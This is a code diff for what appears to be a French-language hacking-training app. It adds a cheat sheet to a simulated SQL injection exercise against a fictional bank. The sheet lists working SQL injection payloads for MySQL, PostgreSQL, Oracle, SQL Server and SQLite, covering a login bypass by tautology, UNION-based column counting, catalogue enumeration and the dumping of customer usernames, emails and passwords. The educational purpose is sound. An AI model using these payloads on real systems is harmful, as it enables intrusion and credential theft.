@@ -1,3 +1,4 @@
+import { type CheatGroup } from '@/components/cheat-sheet';
 import { cmdiEngine } from '@/lib/engines/cmdi';
 import { hashEngine } from '@/lib/engines/hash';
 import { idorEngine } from '@/lib/engines/idor';
@@ -21,6 +22,7 @@ export type Exercise = {
   brief: string;
   kind: ExerciseKind;
   engine?: TerminalEngine;
+  cheatsheet?: CheatGroup[];
 };
 
 export const exercises: Exercise[] = [
@@ -34,6 +36,66 @@ export const exercises: Exercise[] = [
       "Le portail de LexiBank concatène vos champs dans sa requête SQL (MySQL par défaut). Chaîne complète : contournement par tautologie → comptage des colonnes (ORDER BY / null) → énumération du catalogue → extraction de customers. Essayez aussi : db oracle, db postgres, db mssql, db sqlite. Touchez une commande tapée pour la réutiliser, ⧉ pour copier.",
     kind: 'terminal',
     engine: sqliEngine,
+    cheatsheet: [
+      {
+        sgbd: 'MySQL 8 (par défaut)',
+        commands: [
+          "login admin x' OR '1'='1' -- ",
+          "dump x order by 4' -- ",
+          "dump x' union select null, null, null -- ",
+          "dump x' union select null, table_name, null from information_schema.tables where table_schema=database() -- ",
+          "dump x' union select username, email, password from customers -- ",
+        ],
+      },
+      {
+        sgbd: 'PostgreSQL 16',
+        note: "Catalogue information_schema filtré sur le schéma public ; pas de commentaire #.",
+        commands: [
+          'db postgres',
+          "login admin x' OR '1'='1' -- ",
+          "dump x order by 4' -- ",
+          "dump x' union select null, null, null -- ",
+          "dump x' union select null, table_name, null from information_schema.tables where table_schema='public' -- ",
+          "dump x' union select username, email, password from customers -- ",
+        ],
+      },
+      {
+        sgbd: 'Oracle 19c',
+        note: "Catalogue all_tables limité par rownum ; erreurs ORA- ; pas de commentaire #.",
+        commands: [
+          'db oracle',
+          "login admin x' OR '1'='1' -- ",
+          "dump x order by 4' -- ",
+          "dump x' union select null, null, null -- ",
+          "dump x' union select null, table_name, null from all_tables where rownum <= 5 -- ",
+          "dump x' union select username, email, password from customers -- ",
+        ],
+      },
+      {
+        sgbd: 'SQL Server 2022',
+        note: "Catalogue sys.tables ; concaténation avec + ; pas de commentaire #.",
+        commands: [
+          'db mssql',
+          "login admin x' OR '1'='1' -- ",
+          "dump x order by 4' -- ",
+          "dump x' union select null, null, null -- ",
+          "dump x' union select null, name, null from sys.tables -- ",
+          "dump x' union select username, email, password from customers -- ",
+        ],
+      },
+      {
+        sgbd: 'SQLite 3',
+        note: "Schéma dans sqlite_master (colonne name) ; erreurs à la SQLite.",
+        commands: [
+          'db sqlite',
+          "login admin x' OR '1'='1' -- ",
+          "dump x order by 4' -- ",
+          "dump x' union select null, null, null -- ",
+          "dump x' union select null, name, null from sqlite_master where type='table' -- ",
+          "dump x' union select username, email, password from customers -- ",
+        ],
+      },
+    ],
   },
   {
     id: 'ex-cmdi',
